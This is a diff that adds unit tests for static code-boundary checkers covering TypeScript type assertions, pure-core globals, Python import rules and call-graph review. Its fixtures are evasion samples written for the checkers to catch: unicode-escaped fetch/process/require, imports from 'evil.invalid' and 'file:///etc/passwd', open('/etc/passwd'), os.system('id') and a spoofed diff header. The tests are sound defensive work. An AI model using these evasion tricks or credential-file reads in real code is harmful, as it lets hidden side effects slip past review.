@@ -309,6 +309,158 @@ class TsNoTypeAssertionsTemplateTests(unittest.TestCase):
         self.assertEqual(missing_proc.returncode, 2)
         self.assertIs(missing_payload.get("ok"), False)
 
+    def test_catches_unicode_identifier_escapes_and_malformed_escapes(self) -> None:
+        # 涵蓋 `\u0061s`、`\u{61}s`、跳脫 `const`（不得視為 `as const`）與損壞識別字跳脫 fail-closed。
+        sample = self.workdir / "unicode_escaped_as.ts"
+        sample.write_text(
+            "\n".join(
+                [
+                    "interface User { id: string }",
+                    "export function decode(raw: unknown) {",
+                    "  const a = raw \\u0061s User;",
+                    "  const b = raw \\u{61}s User;",
+                    "  const c = raw as \\u0063onst;",
+                    "  const d = \\u006G;",
+                    "  return { a, b, c, d };",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker(str(sample))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-no-type-assertions",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [3, 4, 5, 6])
+        self.assertEqual(
+            [v["rule"] for v in violations],
+            [
+                "no-type-assertion",
+                "no-type-assertion",
+                "no-type-assertion",
+                "malformed-identifier-escape",
+            ],
+        )
+
+    def test_regex_after_control_flow_paren_and_statement_block_vs_division(self) -> None:
+        # 驗證控制流 `)` 與語句區塊 `}` 後方的 `/.../` 正規表示式不會將單引號誤判為字串起點而吞沒後續 `as`。
+        attack = self.workdir / "regex_after_ctrl_or_block.ts"
+        attack.write_text(
+            "\n".join(
+                [
+                    "interface User { id: string }",
+                    "export function check(ok: boolean, s: string, raw: unknown, go: () => void) {",
+                    "  if (ok) /'/.test(s); const a = raw as User; const q1 = \"'\";",
+                    "  if (ok) { go(); } /'/.test(s); const b = raw as User; const q2 = \"'\";",
+                    "  while (false) /'/.test(s); const c = raw as User; const q3 = \"'\";",
+                    "  return { a, b, c, q1, q2, q3 };",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker(str(attack))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-no-type-assertions",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [3, 4, 5])
+
+        benign = self.workdir / "division_controls.ts"
+        benign.write_text(
+            "\n".join(
+                [
+                    "export function mathControls(a: number, b: number, c: number) {",
+                    "  const q1 = (a + b) / c / 2;",
+                    "  const q2 = ({ a: 1 } as const).a / c;",
+                    "  const q3 = ({ valueOf: () => 12 }) / c / 2;",
+                    "  return q1 + q2 + q3;",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_checker(str(benign))
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="ts-no-type-assertions",
+            expected_ok=True,
+        )
+
+    def test_computed_object_keys_and_asi_parenthesized_as_are_not_suppressed(self) -> None:
+        # 驗證計算屬性鍵名 `{ ["k" in obj ? (raw as Evil) : "z"]: 1 }` 與括號型別斷言加換行區塊不會被誤豁免。
+        attack = self.workdir / "computed_key_and_asi_as.ts"
+        attack.write_text(
+            "\n".join(
+                [
+                    "type Evil = string;",
+                    "interface User { id: string }",
+                    "type ValidMap<T> = {",
+                    "  [K in keyof T as K]: T[K]",
+                    "}",
+                    "export function bypasses(obj: Record<string, unknown>, k: string, raw: unknown) {",
+                    '  const o1 = { ["k" in obj ? (raw as Evil) : "z"]: 1 };',
+                    '  const o2 = { ["k" in obj ? raw as Evil : "z"]: 1 };',
+                    '  const o3 = { [k in obj ? raw as Evil : "z"]: 1 };',
+                    "  const o4 = { [k in obj as unknown as string]: 1 };",
+                    "  const u = raw as (User)",
+                    "  { const inner = 1; void inner; }",
+                    "  return { o1, o2, o3, o4, u };",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker(str(attack))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-no-type-assertions",
+            expected_ok=False,
+        )
+        flagged_lines = {int(v["line"]) for v in violations}
+        self.assertEqual(flagged_lines, {7, 8, 9, 10, 11})
+
+        benign = self.workdir / "valid_mapped_and_method_as.ts"
+        benign.write_text(
+            "\n".join(
+                [
+                    "type MutableMap<T> = { -readonly [K in keyof T as `m_${string & K}`]+?: T[K] };",
+                    "type CondMap<T> = { [K in (keyof T extends string ? keyof T : never) as K]: T[K] };",
+                    "export class Adapter {",
+                    "  public async as(n: number): Promise<number> { return n; }",
+                    "}",
+                    "export function identity(m: { [K in 'a' | 'b' as K]: number }): MutableMap<CondMap<typeof m>> {",
+                    "  return {};",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_checker(str(benign))
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="ts-no-type-assertions",
+            expected_ok=True,
+        )
+
 
 @unittest.skipUnless(NODE_BIN is not None, "Node.js >= 18 is required to execute .mjs invariant templates")
 class TsPureCoreBoundaryTemplateTests(unittest.TestCase):
@@ -502,6 +654,174 @@ class TsPureCoreBoundaryTemplateTests(unittest.TestCase):
             bad_proc, bad_payload = self.run_checker("--config", str(cfg_file))
             self.assertEqual(bad_proc.returncode, 2, f"Expected exit 2 for {bad_cfg}")
             self.assertIs(bad_payload.get("ok"), False)
+
+    def test_catches_global_root_destructuring_value_aliasing_and_allows_pure_math(self) -> None:
+        # 攔截對 globalThis / global / window / self 的解構與整包別名，同時放行純值屬性如 globalThis.Math。
+        (self.pure_dir / "global_aliasing.ts").write_text(
+            "\n".join(
+                [
+                    "export function leakGlobals() {",
+                    "  const { fetch: f } = globalThis;",
+                    "  const { process: p } = global;",
+                    "  const { require: r } = window;",
+                    "  const sAlias = self;",
+                    "  const gAlias = globalThis;",
+                    "  const chained = globalThis.window.fetch;",
+                    "  return { f, p, r, sAlias, gAlias, chained };",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker("--pure-dir", str(self.pure_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [2, 3, 4, 5, 6, 7])
+        self.assertTrue(all(v["rule"] == "forbidden-global" for v in violations))
+
+        (self.pure_dir / "global_aliasing.ts").unlink()
+        (self.pure_dir / "pure_global_math.ts").write_text(
+            "\n".join(
+                [
+                    "export function clamp(x: number, box: { window: { width: number } }): number {",
+                    "  const finite = globalThis.Number.isFinite(x) ? x : 0;",
+                    "  return globalThis.Math.max(0, globalThis.Math.min(finite, box.window.width));",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_checker("--pure-dir", str(self.pure_dir))
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=True,
+        )
+
+    def test_catches_unicode_escaped_identifiers_and_malformed_escapes_in_pure_core(self) -> None:
+        (self.pure_dir / "escaped_idents.ts").write_text(
+            "\n".join(
+                [
+                    "export function sneaky(url: string) {",
+                    "  const a = \\u0066etch(url);",
+                    "  const b = \\u0070rocess.env;",
+                    '  const c = \\u0072equire("node:fs");',
+                    "  const d = globalThis.\\u0070rocess;",
+                    "  const e = \\u{66}etch(url);",
+                    "  const bad = \\u{110000}x;",
+                    "  return { a, b, c, d, e, bad };",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker("--pure-dir", str(self.pure_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [2, 3, 4, 5, 6, 7])
+        rules = [v["rule"] for v in violations]
+        self.assertEqual(
+            rules,
+            [
+                "forbidden-global",
+                "forbidden-global",
+                "forbidden-import",
+                "forbidden-global",
+                "forbidden-global",
+                "malformed-identifier-escape",
+            ],
+        )
+
+    def test_interface_object_key_class_field_and_control_flow_regex_do_not_hide_side_effects(self) -> None:
+        (self.pure_dir / "interface_and_regex.ts").write_text(
+            "\n".join(
+                [
+                    "export function run(ok: boolean, s: string, go: () => void) {",
+                    '  const obj = { interface: { run: () => fetch("https://example.invalid") } };',
+                    "  if (ok) /'/.test(s); fetch(\"https://example.invalid\"); const q1 = \"'\";",
+                    "  if (ok) { go(); } /'/.test(s); process.cwd(); const q2 = \"'\";",
+                    "  return { obj, q1, q2 };",
+                    "}",
+                    "export class Holder {",
+                    '  interface = (() => fetch("https://example.invalid"))();',
+                    "}",
+                    "export class HolderAsi {",
+                    "  interface",
+                    "  leak() { return process.env.NODE_ENV; }",
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker("--pure-dir", str(self.pure_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [2, 3, 4, 8, 12])
+        self.assertTrue(all(v["rule"] == "forbidden-global" for v in violations))
+
+    def test_rejects_url_scheme_imports_by_default_unless_allowlisted(self) -> None:
+        (self.pure_dir / "url_schemes.ts").write_text(
+            "\n".join(
+                [
+                    'import "data:text/javascript,export default 1";',
+                    'import " file:///etc/passwd";',
+                    'import "https://evil.invalid/mod.mjs";',
+                    'export * from "http://evil.invalid/mod.mjs";',
+                    "export async function loadInline() {",
+                    '  return import("DATA:text/javascript;base64,ZXhwb3J0IGRlZmF1bHQgMQ==");',
+                    "}",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_checker("--pure-dir", str(self.pure_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual(len(violations), 5)
+        self.assertTrue(all(v["rule"] == "forbidden-import" for v in violations))
+
+        # 顯式透過 --allowed-imports data: 放行 data: 時，僅剩 file:/https:/http: 三筆被攔截。
+        allow_proc, allow_payload = self.run_checker(
+            "--pure-dir",
+            str(self.pure_dir),
+            "--allowed-imports",
+            "data:",
+        )
+        self.assertEqual(allow_proc.returncode, 1)
+        rem_violations = assert_valid_json_report(
+            self,
+            allow_payload,
+            expected_invariant="ts-pure-core-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in rem_violations], [2, 3, 4])
 
 
 class PyImportBoundaryTemplateTests(unittest.TestCase):
@@ -819,6 +1139,129 @@ class PyImportBoundaryTemplateTests(unittest.TestCase):
         self.assertEqual(unknown_flag_proc.returncode, 2)
         self.assertIs(unknown_payload.get("ok"), False)
 
+    def test_class_scope_and_bare_annassign_do_not_shadow_forbidden_builtins(self) -> None:
+        # Python 類別屬性／方法不會進入方法或推導式詞法作用域，且模組／類別層級裸 `open: object` 不建立變數綁定。
+        (self.pure_dir / "scope_leaks.py").write_text(
+            "\n".join(
+                [
+                    "open: object",
+                    "TOP = open('/etc/passwd')",
+                    "",
+                    "class BareAnnotated:",
+                    "    eval: object",
+                    "    VAL = eval('1 + 1')",
+                    "",
+                    "class MethodShadow:",
+                    "    def open(self) -> None:",
+                    "        pass",
+                    "",
+                    "    def steal(self) -> object:",
+                    "        return open('/etc/passwd')",
+                    "",
+                    "    fn = lambda self: open('/etc/passwd')",
+                    "    items = [open('/etc/passwd') for _ in [1]]",
+                    "",
+                    "def global_ann() -> object:",
+                    "    global exec",
+                    "    exec: object",
+                    "    return exec('pass')",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_cli("--pure-dir", str(self.pure_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="py-import-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [2, 6, 13, 15, 16, 21])
+        self.assertTrue(all(v["rule"] == "forbidden-call" for v in violations))
+
+        (self.pure_dir / "scope_leaks.py").unlink()
+        (self.pure_dir / "local_fn_shadow.py").write_text(
+            "\n".join(
+                [
+                    "def safe_local(flag: bool) -> str:",
+                    "    open: object = lambda p: str(p)",
+                    "    return open('ok') if flag else 'noop'",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_cli("--pure-dir", str(self.pure_dir))
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="py-import-boundary",
+            expected_ok=True,
+        )
+
+    def test_allow_module_os_path_restricts_root_os_binding(self) -> None:
+        # `--allow-module os.path` 放行 `import os.path` 與 `os.path.join`，但嚴格攔截 `os.system`、`os.environ` 與裸 `os` 別名。
+        (self.pure_dir / "allowed_os_path.py").write_text(
+            "\n".join(
+                [
+                    "import os.path",
+                    "",
+                    "def join_clean(a: str, b: str) -> str:",
+                    "    p = os.path",
+                    "    return os.path.normpath(os.path.join(a, b)) + str(bool(p))",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_cli(
+            "--pure-dir",
+            str(self.pure_dir),
+            "--allow-module",
+            "os.path",
+        )
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="py-import-boundary",
+            expected_ok=True,
+        )
+
+        (self.pure_dir / "abuse_os_root.py").write_text(
+            "\n".join(
+                [
+                    "import os.path",
+                    "",
+                    "def escape() -> object:",
+                    "    os.system('id')",
+                    "    env = os.environ",
+                    "    root_ref = os",
+                    "    return env, root_ref",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        bad_proc, bad_payload = self.run_cli(
+            "--pure-dir",
+            str(self.pure_dir),
+            "--allow-module",
+            "os.path",
+        )
+        self.assertEqual(bad_proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            bad_payload,
+            expected_invariant="py-import-boundary",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [4, 5, 6])
+        self.assertTrue(all(v["rule"] == "forbidden-import" for v in violations))
+
 
 class PyCallGraphImpactTemplateTests(unittest.TestCase):
     def setUp(self) -> None:
@@ -1062,6 +1505,195 @@ class PyCallGraphImpactTemplateTests(unittest.TestCase):
         self.assertEqual(violations[0]["rule"], "symlink-rejected")
         self.assertEqual(len(payload["skippedSymlinks"]), 1)  # type: ignore[arg-type]
 
+    def test_diff_parser_hunk_counting_c_quoted_utf8_tab_timestamps_and_pure_renames(self) -> None:
+        (self.src_dir / "billing" / "pricing.py").write_text(
+            "def quote_total(unit_cents: int, qty: int) -> int:\n    return unit_cents * qty\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "billing" / "__init__.py").write_text(
+            "from .pricing import quote_total\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "spoof_target.py").write_text(
+            "from billing import quote_total\nVAL = quote_total(10, 2)\n",
+            encoding="utf-8",
+        )
+
+        # 1. Hunk 內新增的 `+` 程式碼即便形成 `+++ b/workspace/spoof_target.py`，亦不得偽造已審查檔案標頭。
+        spoofed_diff = "\n".join(
+            [
+                "diff --git a/workspace/billing/pricing.py b/workspace/billing/pricing.py",
+                "--- a/workspace/billing/pricing.py\t2026-01-01 00:00:00 +0000",
+                "+++ b/workspace/billing/pricing.py\t2026-01-01 00:00:01 +0000",
+                "@@ -1,2 +1,3 @@",
+                " def quote_total(unit_cents: int, qty: int) -> int:",
+                "+++ b/workspace/spoof_target.py",
+                "     return unit_cents * qty",
+            ]
+        )
+        spoof_proc, spoof_payload = self.run_cli(
+            "--scan-dir",
+            "workspace",
+            "--symbol",
+            "billing.pricing:quote_total",
+            "--require-caller-review-in-diff",
+            "--stdin-diff",
+            stdin_text=spoofed_diff,
+        )
+        self.assertEqual(spoof_proc.returncode, 1)
+        spoof_violations = assert_valid_json_report(
+            self,
+            spoof_payload,
+            expected_invariant="py-call-graph-impact",
+            expected_ok=False,
+        )
+        self.assertEqual(len(spoof_violations), 1)
+        self.assertEqual(spoof_violations[0]["file"], "workspace/spoof_target.py")
+        self.assertEqual(spoof_violations[0]["rule"], "uninspected-impact-caller")
+
+        # 2. C-quoted UTF-8 八進位路徑、`+++ b/...\t<timestamp>` 與 Git 100% 純 rename 均應正確識別為已納入 diff。
+        (self.src_dir / "spoof_target.py").unlink()
+        (self.src_dir / "中.py").write_text(
+            "from billing import quote_total\nA = quote_total(10, 2)\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "tab_caller.py").write_text(
+            "from billing import quote_total\nB = quote_total(20, 3)\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "renamed_caller.py").write_text(
+            "from billing import quote_total\nC = quote_total(30, 4)\n",
+            encoding="utf-8",
+        )
+        valid_diff = "\n".join(
+            [
+                'diff --git "a/workspace/\\344\\270\\255.py" "b/workspace/\\344\\270\\255.py"',
+                '--- "a/workspace/\\344\\270\\255.py"\t2026-01-01 00:00:00 +0000',
+                '+++ "b/workspace/\\344\\270\\255.py"\t2026-01-01 00:00:01 +0000',
+                "@@ -1,2 +1,2 @@",
+                " from billing import quote_total",
+                "+A = quote_total(10, 2)",
+                "diff --git a/workspace/tab_caller.py b/workspace/tab_caller.py",
+                "--- a/workspace/tab_caller.py\t2026-01-01 00:00:00 +0000",
+                "+++ b/workspace/tab_caller.py\t2026-01-01 00:00:01 +0000",
+                "@@ -1,2 +1,2 @@",
+                " from billing import quote_total",
+                "+B = quote_total(20, 3)",
+                "diff --git a/workspace/old_caller.py b/workspace/renamed_caller.py",
+                "similarity index 100%",
+                "rename from workspace/old_caller.py",
+                "rename to workspace/renamed_caller.py",
+            ]
+        )
+        ok_proc, ok_payload = self.run_cli(
+            "--scan-dir",
+            "workspace",
+            "--symbol",
+            "billing.pricing:quote_total",
+            "--require-caller-review-in-diff",
+            "--stdin-diff",
+            stdin_text=valid_diff,
+        )
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="py-call-graph-impact",
+            expected_ok=True,
+        )
+
+        # 3. 損壞的引號標頭應 fail-closed 回傳 exit 2。
+        bad_diff_proc, bad_diff_payload = self.run_cli(
+            "--scan-dir",
+            "workspace",
+            "--symbol",
+            "billing.pricing:quote_total",
+            "--require-caller-review-in-diff",
+            "--stdin-diff",
+            stdin_text='+++ "b/workspace/unterminated.py\n',
+        )
+        self.assertEqual(bad_diff_proc.returncode, 2)
+        self.assertIs(bad_diff_payload.get("ok"), False)
+
+    def test_comprehension_target_does_not_leak_and_classdef_keywords_are_checked(self) -> None:
+        (self.src_dir / "billing" / "pricing.py").write_text(
+            "def quote_total(unit_cents: int, qty: int) -> int:\n    return unit_cents * qty\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "billing" / "__init__.py").write_text(
+            "from .pricing import quote_total\n",
+            encoding="utf-8",
+        )
+        (self.src_dir / "comp_leak.py").write_text(
+            "\n".join(
+                [
+                    "from billing import quote_total",
+                    "",
+                    "class Meta(type):",
+                    "    def __new__(mcls, name, bases, ns, **kwargs):",
+                    "        return super().__new__(mcls, name, bases, ns)",
+                    "",
+                    "class Configured(metaclass=Meta, bad_kw=quote_total(100)):",
+                    "    pass",
+                    "",
+                    "def run_calls() -> list[int]:",
+                    "    local_list = [quote_total for quote_total in [1, 2]]",
+                    "    bad_outer_iter = [x for quote_total in [quote_total(100)] for x in [quote_total]]",
+                    "    after_comp = quote_total(200)",
+                    "    return local_list + bad_outer_iter + [after_comp]",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        proc, payload = self.run_cli("--scan-dir", str(self.src_dir))
+        self.assertEqual(proc.returncode, 1)
+        violations = assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="py-call-graph-impact",
+            expected_ok=False,
+        )
+        self.assertEqual([v["line"] for v in violations], [7, 12, 13])
+        self.assertTrue(all(v["rule"] == "call-arity-mismatch" for v in violations))
+
+        # 推導式主體內部的同名迭代變數，以及 `:=` 海象運算子對外層函式的合法綁定皆不應誤報。
+        (self.src_dir / "comp_leak.py").write_text(
+            "\n".join(
+                [
+                    "from billing import quote_total",
+                    "",
+                    "def valid_comp_and_walrus() -> int:",
+                    "    vals = [quote_total() for quote_total in [lambda: 7]]",
+                    "    _ = [(quote_total := (lambda: 9)) for _ in [1]]",
+                    "    return vals[0] + quote_total()",
+                ]
+            )
+            + "\n",
+            encoding="utf-8",
+        )
+        ok_proc, ok_payload = self.run_cli("--scan-dir", str(self.src_dir))
+        self.assertEqual(ok_proc.returncode, 0, ok_proc.stderr)
+        assert_valid_json_report(
+            self,
+            ok_payload,
+            expected_invariant="py-call-graph-impact",
+            expected_ok=True,
+        )
+
+    def test_duplicate_module_name_across_scan_dirs_fails_closed(self) -> None:
+        root_a = self.workdir / "root_a"
+        root_b = self.workdir / "root_b"
+        root_a.mkdir()
+        root_b.mkdir()
+        (root_a / "shared_name.py").write_text("def calc(a: int, b: int) -> int:\n    return a + b\n", encoding="utf-8")
+        (root_b / "shared_name.py").write_text("def calc(a: int) -> int:\n    return a\n", encoding="utf-8")
+
+        proc, payload = self.run_cli("--scan-dir", "root_a", "--scan-dir", "root_b")
+        self.assertEqual(proc.returncode, 2)
+        self.assertIs(payload.get("ok"), False)
+        self.assertIn("shared_name", str(payload.get("error")))
+
 
 @unittest.skipUnless(NODE_BIN is not None, "Node.js >= 18 is required to execute run-invariants.mjs")
 class RunInvariantsRunnerTemplateTests(unittest.TestCase):
@@ -1300,6 +1932,41 @@ class RunInvariantsRunnerTemplateTests(unittest.TestCase):
                     self.assertEqual(violations[0]["rule"], "unreadable-directory")
         finally:
             os.chmod(blocked, 0o700)
+
+    def test_allows_dotdotdata_subdir_script_and_cwd_inside_base_dir(self) -> None:
+        dotdot_dir = self.repo_dir / "..data"
+        dotdot_dir.mkdir()
+        shutil.copy2(TS_NO_AS_SCRIPT, dotdot_dir / "ts-no-type-assertions.mjs")
+        (dotdot_dir / "clean.ts").write_text(
+            "export const ITEMS = ['a', 'b'] as const;\n",
+            encoding="utf-8",
+        )
+        cfg = self.repo_dir / "invariants.json"
+        cfg.write_text(
+            json.dumps(
+                {
+                    "steps": [
+                        {
+                            "id": "dotdotdata-ts",
+                            "runtime": "node",
+                            "script": "..data/ts-no-type-assertions.mjs",
+                            "cwd": "..data",
+                            "args": ["clean.ts"],
+                        }
+                    ]
+                }
+            ),
+            encoding="utf-8",
+        )
+        proc, payload = self.run_runner("--config", str(cfg), "--base-dir", str(self.repo_dir))
+        self.assertEqual(proc.returncode, 0, proc.stderr + proc.stdout)
+        assert_valid_json_report(
+            self,
+            payload,
+            expected_invariant="run-invariants",
+            expected_ok=True,
+        )
+        self.assertEqual(payload.get("checkedFiles"), 1)
 
 
 if __name__ == "__main__":
